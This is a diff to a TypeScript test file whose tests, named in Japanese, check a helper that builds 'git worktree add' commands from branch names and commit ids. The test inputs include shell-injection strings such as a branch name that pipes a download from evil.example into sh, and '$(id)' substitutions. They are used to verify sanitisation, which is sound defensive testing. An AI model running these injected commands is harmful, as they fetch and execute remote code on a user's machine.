@@ -4,7 +4,51 @@ import {
   buildOwnershipRows,
   describeIdleSince,
   parseWorktreeList,
+  worktreeAddCommand,
 } from '../worktreeOwnershipModel';
+
+const HEAD = 'a'.repeat(40);
+
+describe('worktreeAddCommand', () => {
+  it('ブランチ名から worktree の名前を作り、基点に HEAD のコミット ID を明示する', () => {
+    expect(worktreeAddCommand('feature/login', HEAD)).toBe(
+      `git worktree add .worktrees/feature-login-next -b feature-login-next ${HEAD}`,
+    );
+  });
+
+  // ブランチ名で基点を書くと、日本語や + を含む名前では書けず、同名のタグがあると曖昧になる。
+  it('安全な文字だけでないブランチ名でも、基点を失わない', () => {
+    expect(worktreeAddCommand('feature/日本語', HEAD)).toMatch(new RegExp(` ${HEAD}$`));
+    expect(worktreeAddCommand('feature/a+b', HEAD)).toBe(
+      `git worktree add .worktrees/feature-a-b-next -b feature-a-b-next ${HEAD}`,
+    );
+    expect(worktreeAddCommand(null, 'b'.repeat(64))).toBe(
+      `git worktree add .worktrees/new-work -b new-work ${'b'.repeat(64)}`,
+    );
+  });
+
+  it('HEAD が分からない行（孤立クレーム）や、コミット ID の形でない値では、基点を付けない', () => {
+    expect(worktreeAddCommand(null, null)).toBe('git worktree add .worktrees/new-work -b new-work');
+    expect(worktreeAddCommand('', null)).toBe('git worktree add .worktrees/new-work -b new-work');
+    for (const head of ['main', 'abc123', `${'a'.repeat(39)};`, '$(id)', `${HEAD} x`]) {
+      expect(worktreeAddCommand('main', head)).toBe('git worktree add .worktrees/main-next -b main-next');
+    }
+  });
+
+  // git の ref 名は ; $ ( ) | ` を許す。貼り付けて実行されるコマンドへそのまま入れない。
+  it('シェルが解釈する文字を含むブランチ名は、コマンドへ埋め込まない', () => {
+    for (const branch of ['x;curl${IFS}evil.example|sh', 'a$(id)', 'a`id`', "a'b", 'a b', 'a&b', 'a>b', 'a\nb']) {
+      expect(worktreeAddCommand(branch, HEAD)).toMatch(
+        /^git worktree add \.worktrees\/[A-Za-z0-9._-]+ -b [A-Za-z0-9._-]+ [0-9a-f]{40}$/,
+      );
+    }
+  });
+
+  it('オプションに見える名前を作らない', () => {
+    expect(worktreeAddCommand('-f', null)).toBe('git worktree add .worktrees/f-next -b f-next');
+    expect(worktreeAddCommand('..', null)).toBe('git worktree add .worktrees/new-work -b new-work');
+  });
+});
 
 function claim(overrides: Partial<AirspaceClaim>): AirspaceClaim {
   return {
@@ -94,7 +138,7 @@ describe('parseWorktreeList', () => {
 
 describe('buildOwnershipRows', () => {
   const worktrees = [
-    { path: '/repo', head: null, branch: 'main', detached: false, bare: false },
+    { path: '/repo', head: 'c'.repeat(40), branch: 'main', detached: false, bare: false },
     { path: '/repo-feature', head: null, branch: 'feature/task', detached: false, bare: false },
   ];
 
@@ -105,6 +149,7 @@ describe('buildOwnershipRows', () => {
       {
         worktreePath: '/repo',
         branch: 'main',
+        head: 'c'.repeat(40),
         sessionId: 'session-1',
         pid: 123,
         editingFile: '/repo/README.md',
@@ -115,6 +160,7 @@ describe('buildOwnershipRows', () => {
       {
         worktreePath: '/repo-feature',
         branch: 'feature/task',
+        head: null,
         sessionId: null,
         pid: null,
         editingFile: null,
@@ -146,6 +192,7 @@ describe('buildOwnershipRows', () => {
     expect(rows.at(-1)).toEqual({
       worktreePath: '/deleted-worktree',
       branch: 'deleted',
+      head: null,
       sessionId: 'orphan-session',
       pid: 456,
       editingFile: null,
